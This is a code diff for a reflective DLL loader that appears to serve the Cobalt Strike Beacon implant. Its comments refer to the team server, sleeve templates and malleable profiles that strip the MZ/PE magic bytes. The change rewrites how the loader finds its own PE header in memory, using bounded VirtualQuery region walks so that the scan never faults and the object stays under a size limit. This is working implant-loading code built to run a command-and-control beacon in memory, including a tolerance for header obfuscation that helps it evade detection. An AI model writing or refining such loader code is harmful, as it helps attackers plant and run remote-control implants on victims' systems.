@@ -136,91 +136,90 @@ static __forceinline int bw_wieq(const unsigned short * a, const unsigned short 
 #define BW_NO_VECTOR
 #endif
 
-/* is the page that holds p committed and readable? (the scan below never
- * touches memory this did not vouch for) */
-static __forceinline int bw_readable(BW_VQUERY pVQ, const void * p) {
-    MEMORY_BASIC_INFORMATION mbi;
-    if (pVQ(p, &mbi, sizeof(mbi)) == 0)
-        return 0;
-    return mbi.State == MEM_COMMIT && (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) == 0;
-}
-
-/* Where an RVA sits in a flat file copy of the image. The sleeve templates
- * are built with FileAlignment 0x200 and SectionAlignment 0x1000, so a raw
- * offset is NOT the RVA (.text: RVA 0x1000, raw 0x400; the x64 export:
- * RVA 0x23d90, raw 0x23190). 0xFFFFFFFF when no section holds it. */
-static __forceinline DWORD bw_to_flat(IMAGE_NT_HEADERS * nth, DWORD rva) {
-    IMAGE_SECTION_HEADER * sec = IMAGE_FIRST_SECTION(nth);
-    WORD i, n;
-    if (rva < nth->OptionalHeader.SizeOfHeaders)
-        return rva;
-    n = nth->FileHeader.NumberOfSections;
-    for (i = 0; i < n; i++) {
-        DWORD va = sec[i].VirtualAddress;
-        DWORD sz = sec[i].Misc.VirtualSize ? sec[i].Misc.VirtualSize : sec[i].SizeOfRawData;
-        if (rva >= va && rva - va < sz)
-            return rva - va + sec[i].PointerToRawData;
-    }
-    return 0xFFFFFFFF;
-}
-
-/* Is c the DOS header of the image we are running from?
+/* Is c the DOS header of the image we are running from? (c + 0x3C has
+ * already been read by the caller: a sane e_lfanew.)
  *
  * It does NOT look for MZ / PE\0\0: the profile may replace both (the stock
  * Fortra loader carried those two magics as compares and the team server
  * patched them per export - BeaconRDLL.fixLoaderMZ / fixLoaderPE); the
  * fields around them are what a profile cannot change. A candidate passes
  * when it parses as an image of our architecture whose export table puts a
- * function exactly where we sit in the file copy (the loader IS the export,
- * so that ties the header to US: an image embedded in the beacon's own data
- * cannot pass by accident). x86's pc is a return address a few bytes into
- * the function, hence the 0x200 slack instead of an exact match.
- * Every read past the candidate's first 0x40 bytes is vouched for with
- * VirtualQuery before it is made. */
-static __forceinline int bw_is_home(BW_VQUERY pVQ, unsigned char * c, BW_PTR pc) {
-    DWORD lf, mine, nfuncs, i, soi, exp_rva, nsec, of;
+ * function exactly where we sit (the loader IS the export, so that ties the
+ * header to US: an image embedded in the beacon's own data cannot pass by
+ * accident). x86's pc is a return address a few bytes into the function,
+ * hence the 0x200 slack instead of an exact match.
+ *
+ * The templates are built with FileAlignment 0x200 and SectionAlignment
+ * 0x1000, so a raw offset is NOT the RVA (.text: RVA 0x1000, raw 0x400; the
+ * x64 export: RVA 0x23df0, raw 0x231f0): both sides are taken to RVAs
+ * through the section table.
+ *
+ * [c, high) is memory the caller knows to be committed and readable; every
+ * read made here is checked against high first, so a false candidate can
+ * only read what is there to be read. */
+static __forceinline int bw_is_home(unsigned char * c, BW_PTR pc, unsigned char * high) {
+    DWORD mine, rva, nfuncs, i, exp_rva, nsec, of, fo;
     IMAGE_NT_HEADERS * nth;
+    IMAGE_SECTION_HEADER * sec;
     IMAGE_EXPORT_DIRECTORY * ed;
     DWORD * funcs;
 
-    lf = *(DWORD *)(c + 0x3C);
-    if (lf < 0x40 || lf >= 0x10000)
-        return 0;
-    nth = (IMAGE_NT_HEADERS *)(c + lf);
-    if (!bw_readable(pVQ, nth) || !bw_readable(pVQ, (unsigned char *)nth + 0x100))
+    nth = (IMAGE_NT_HEADERS *)(c + *(DWORD *)(c + 0x3C));
+    if ((unsigned char *)nth + 0x100 > high)
         return 0;
     if (nth->FileHeader.Machine != BW_MACHINE
         || nth->FileHeader.SizeOfOptionalHeader != sizeof(IMAGE_OPTIONAL_HEADER)
         || nth->OptionalHeader.Magic != BW_OPT_MAGIC)
         return 0;
     nsec = nth->FileHeader.NumberOfSections;
-    soi  = nth->OptionalHeader.SizeOfImage;
-    if (nsec == 0 || nsec > 96 || soi == 0 || soi > 0x10000000UL)
+    if (nsec == 0 || nsec > 96)
         return 0;
-    if (!bw_readable(pVQ, (unsigned char *)IMAGE_FIRST_SECTION(nth) + sizeof(IMAGE_SECTION_HEADER) * nsec))
+    sec = IMAGE_FIRST_SECTION(nth);
+    if ((unsigned char *)sec + sizeof(IMAGE_SECTION_HEADER) * nsec > high)
         return 0;
     exp_rva = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
-    if (exp_rva == 0 || exp_rva + sizeof(IMAGE_EXPORT_DIRECTORY) > soi)
-        return 0;
-    of = bw_to_flat(nth, exp_rva);
-    if (of == 0xFFFFFFFF)
+    mine = (DWORD)(pc - (BW_PTR)c);
+
+    /* one pass over the section table: the export directory's place in the
+     * file copy, and the RVA of the place we sit */
+    of = 0xFFFFFFFF;
+    rva = 0xFFFFFFFF;
+    for (i = 0; i < nsec; i++) {
+        DWORD va = sec[i].VirtualAddress;
+        DWORD vs = sec[i].Misc.VirtualSize;
+        DWORD rs = sec[i].SizeOfRawData;
+        DWORD ptr = sec[i].PointerToRawData;
+        if (exp_rva >= va && exp_rva - va < (vs ? vs : rs))
+            of = exp_rva - va + ptr;
+        if (mine >= ptr && mine - ptr < rs)
+            rva = va + (mine - ptr);
+    }
+    if (of == 0xFFFFFFFF || c + of + 0x28 > high)
         return 0;
     ed = (IMAGE_EXPORT_DIRECTORY *)(c + of);
-    if (!bw_readable(pVQ, ed) || !bw_readable(pVQ, (unsigned char *)ed + 0x28))
-        return 0;
     nfuncs = ed->NumberOfFunctions;
     if (nfuncs == 0 || nfuncs > 4096)
         return 0;
-    of = bw_to_flat(nth, ed->AddressOfFunctions);
-    if (of == 0xFFFFFFFF)
+
+    /* and the place of its function array */
+    exp_rva = ed->AddressOfFunctions;
+    fo = 0xFFFFFFFF;
+    for (i = 0; i < nsec; i++) {
+        DWORD va = sec[i].VirtualAddress;
+        DWORD vs = sec[i].Misc.VirtualSize;
+        DWORD rs = sec[i].SizeOfRawData;
+        DWORD ptr = sec[i].PointerToRawData;
+        if (exp_rva >= va && exp_rva - va < (vs ? vs : rs))
+            fo = exp_rva - va + ptr;
+    }
+    if (fo == 0xFFFFFFFF || c + fo + 4 * nfuncs > high)
         return 0;
-    funcs = (DWORD *)(c + of);
-    if (!bw_readable(pVQ, funcs) || !bw_readable(pVQ, funcs + (nfuncs - 1)))
+    funcs = (DWORD *)(c + fo);
+    if (rva == 0xFFFFFFFF)
         return 0;
-    mine = (DWORD)(pc - (BW_PTR)c);
     for (i = 0; i < nfuncs; i++) {
-        of = bw_to_flat(nth, funcs[i]);
-        if (of != 0xFFFFFFFF && of <= mine && mine - of < 0x200)
+        DWORD f = funcs[i];
+        if (f <= rva && rva - f < 0x200)
             return 1;
     }
     return 0;
@@ -447,10 +446,12 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * probe read pages it had not vouched for, and a profile may replace
      * both magics.
      *
-     * Only pages VirtualQuery calls committed and readable are scanned. A
-     * candidate in the last 0x40 bytes of a page keeps its e_lfanew on the
-     * next page, so those are only considered when that page is readable
-     * too. */
+     * Two walks with VirtualQuery first, one region per step, measure the
+     * run of committed, readable memory around our page: [low, high). The
+     * scan stays inside it and bw_is_home compares every far read against
+     * high - so no probe can fault, and no per-candidate syscall is needed
+     * (the first version asked VirtualQuery nine times per candidate and
+     * grew the object 1.5KB past the wall: run 47575200646). */
     {
         MEMORY_BASIC_INFORMATION mbi;
 #if defined(_M_X64)
@@ -460,33 +461,52 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
 #endif
         unsigned char * mine = (unsigned char *)(pc & ~(BW_PTR)0xFFF);
         unsigned char * floor = mine - 0x400000;
-        unsigned char * page;
+        unsigned char * low, * high, * p, * c;
 
         flat = NULL;
         if (pVQ((LPCVOID)mine, &mbi, sizeof(mbi)) != 0
             && mbi.AllocationBase != NULL
             && (unsigned char *)mbi.AllocationBase > floor)
             floor = (unsigned char *)mbi.AllocationBase;
-        for (page = mine; page >= floor && flat == NULL; page -= 0x1000) {
-            unsigned char * lo = page < floor ? floor : page;
-            unsigned char * top = page + 0x1000;
-            unsigned char * c;
-            if (top > (unsigned char *)pc)
-                top = (unsigned char *)pc;
-            if (!bw_readable(pVQ, page))
-                continue;
-            if (top > page + 0xFC0 && !bw_readable(pVQ, page + 0x1000))
-                top = page + 0xFC0;
-            BW_NO_VECTOR
-            for (c = top; c > lo; ) {
-                DWORD lf;
-                c--;
-                lf = *(DWORD *)(c + 0x3C);
-                if (lf >= 0x40 && lf < 0x10000 && bw_is_home(pVQ, c, pc)) {
-                    flat = c;
-                    break;
-                }
+
+        /* up: one region per query, as far as it is all readable, 64MB cap */
+        high = mine + 0x1000;
+        p = high;
+        for (;;) {
+            if (pVQ((LPCVOID)p, &mbi, sizeof(mbi)) == 0
+                || mbi.State != MEM_COMMIT
+                || (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) != 0)
+                break;
+            p = (unsigned char *)mbi.BaseAddress + mbi.RegionSize;
+            if (p <= high || p > mine + 0x4000000)
+                break;
+            high = p;
+        }
+        /* down: the same, not past the floor */
+        low = mine;
+        for (;;) {
+            if (low <= floor) {
+                low = floor;
+                break;
             }
+            if (pVQ((LPCVOID)(low - 1), &mbi, sizeof(mbi)) == 0
+                || mbi.State != MEM_COMMIT
+                || (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) != 0)
+                break;
+            p = (unsigned char *)mbi.BaseAddress;
+            if (p >= low)
+                break;
+            low = p < floor ? floor : p;
+        }
+
+        BW_NO_VECTOR
+        for (c = (unsigned char *)pc; c > low && flat == NULL; ) {
+            DWORD lf;
+            c--;
+            /* c + 0x40 is still below the end of our own page, inside [low, high) */
+            lf = *(DWORD *)(c + 0x3C);
+            if (lf >= 0x40 && lf < 0x10000 && bw_is_home(c, pc, high))
+                flat = c;
         }
         if (flat == NULL)
             return 0;
